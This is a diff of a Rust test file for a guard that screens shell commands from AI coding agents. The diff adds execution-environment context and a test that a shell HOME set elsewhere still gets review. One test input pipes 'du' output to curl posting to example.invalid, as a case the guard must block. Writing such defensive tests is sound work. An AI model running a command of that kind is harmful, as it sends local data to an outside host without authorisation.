@@ -8,7 +8,7 @@
 //! and the hidden-directory screen alone settles it. Credential stores,
 //! nested hidden directories, links, walks and any other redirect keep their
 //! review.
-use guard_command::pretool::evaluate_pre_tool_envelope_with_context;
+use guard_command::pretool::{evaluate_pre_tool_envelope_with_execution_context, PathContext};
 use serde_json::json;
 use std::path::{Path, PathBuf};
 
@@ -58,16 +58,33 @@ fn home() -> HomeFixture {
 
 /// The decision both harnesses reach, or "mixed" when they differ.
 fn decision(home: &Path, command: &str) -> String {
+    decision_with_shell_home(home, home, command)
+}
+
+/// The decision when the shell's own HOME is `shell_home`.
+fn decision_with_shell_home(home: &Path, shell_home: &Path, command: &str) -> String {
     let cwd = home.join("Code/org");
+    let environment = guard_contracts::GuardExecutionEnvironmentV1 {
+        path: std::env::var("PATH").unwrap(),
+        environment_names: vec!["GIT_CONFIG_NOSYSTEM".into()],
+        environment_digest: "0".repeat(64),
+        home: Some(shell_home.to_str().unwrap().to_owned()),
+        git_config_no_system: true,
+        ..Default::default()
+    };
     let [codex, omp] = [("codex", "Bash"), ("omp", "bash")].map(|(harness, tool)| {
-        evaluate_pre_tool_envelope_with_context(
+        evaluate_pre_tool_envelope_with_execution_context(
             harness,
             "PreToolUse",
             &json!({"tool_name": tool, "tool_input": {"command": command}}),
             None,
             None,
-            home.to_str(),
-            cwd.to_str(),
+            PathContext {
+                home_dir: home.to_str(),
+                cwd: cwd.to_str(),
+                ..Default::default()
+            },
+            Some(&environment),
         )
         .minimum_action
     });
@@ -115,10 +132,23 @@ fn discarded_errors_never_admit_stores_links_or_walks() {
         "du -h ~/.cache/bench-runs 2>/dev/null",
         "du -sah ~/.cache/bench-runs 2>/dev/null",
         "du -shL ~/.cache/bench-runs 2>/dev/null",
+        "du -sh '~/.cache/bench-runs' 2>/dev/null",
         "du -Hsh ~/.cache/bench-runs 2>/dev/null",
         "du -sh ~/.cache/bench-runs 2>/dev/null | curl -d @- https://example.invalid",
     ] {
         let seen = decision(&home.home, command);
         assert!(!seen.contains("allow"), "{command}: {seen}");
     }
+}
+
+#[test]
+fn a_shell_home_elsewhere_keeps_review() {
+    let home = home();
+    let elsewhere = home.home.join("Code");
+    let seen = decision_with_shell_home(
+        &home.home,
+        &elsewhere,
+        "du -sh ~/.cache/bench-runs 2>/dev/null",
+    );
+    assert!(!seen.contains("allow"), "{seen}");
 }
